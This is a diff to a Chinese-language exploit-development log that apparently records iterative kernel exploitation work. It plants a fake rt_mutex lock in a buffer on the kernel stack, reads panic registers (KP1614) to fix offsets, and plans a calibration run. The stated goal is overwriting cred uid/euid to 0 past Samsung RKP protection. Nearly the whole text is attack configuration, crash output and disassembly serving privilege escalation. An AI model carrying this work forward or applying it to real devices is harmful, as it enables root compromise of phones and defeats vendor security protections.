@@ -3029,3 +3029,33 @@ KP1613:
  3) 若 .data 普遍只读 ⇒ 改打**可写内存**：cred 对象(heap, +4/+20 写 0 ⇒ uid/euid=0) 或 task->addr_limit
     （注意 A163：Samsung RKP 会报 "RKP CRED PROTECTION VIOLATION" —— 需要用本轮这个**精确**写复测）
 ```
+
+## A217–A218（round 1048）：假锁落在 MCAST 缓冲内时，`owner` 槽不是我们写的 0
+
+### A217 `G12_R1_PC_SB` 早已存在（★2281），且在栈泄漏之后应用
+```
+run_stage 内：
+  { const char *_ps = getenv("G12_R1_PC_SB"); if (_ps&&_ps[0]) g_pc = g_stack_base + off; }
+  { const char *_rs = getenv("G12_R1_RIGHT_SB"); ... g_right = g_stack_base + off; }
+⇒ 可直接把 parent/child 指到我们涂过的栈地址
+```
+
+### A218 写"自己的缓冲"也崩，且 owner 是同一个常量垃圾值
+```
+配置：G12_R1_PC_SB=0x3c58（parent=buf-8 ⇒ 写 *(buf+0)）、G12_R1_RIGHT=0
+      G12_FLOCK_SB=0x3c60（lk=buf）、G12_PI_DUP=1、G12_LM_SELF=1
+KP1614: Unable to handle kernel paging request at 00400268b9004aa8
+        pc : rt_mutex_adjust_prio_chain+0x35c   lr : +0x330（erase 已过）
+        x1 : ffffff8035eb3c70 (=lk+0x10)  x0 : ffffff8035eb3ce0 (=buf+0x80=waiter)
+反汇编 +0x34c: ldr x13,[x1,#16]!  ⇒ x13 = lock->owner = *(lk+0x20) = *(buf+0x20)
+⇒ 与 KP1612 **完全相同的 0x00400268b9004aa8** ⇒ buf+0x20 在内核栈上**不是**我们用户缓冲的 +0x20
+   （即 MCAST 缓冲在内核栈的映射在低区与 STAMP_OFF 假设不符；0x80/0xb8 区已被证明是对的）
+```
+
+### 下一轮（一次标定解决）
+```
+G12_TAGS=1（整个缓冲按 0xAA…|k*8 填） + G12_FLOCK_SB=0x3c60 + G12_PI_DUP + G12_LM_SELF
+⇒ 崩溃时读 KP 的 x13(owner)、x0(node)、x1(root)：
+   · x13 = 0xAA…|kk ⇒ **直接给出 lk+0x20 在缓冲里的真实字节偏移**（kk）
+   · 据此修正 STAMP_OFF 低区（或干脆把 lk 挪到高区 0xa0，那里映射已确认）
+```
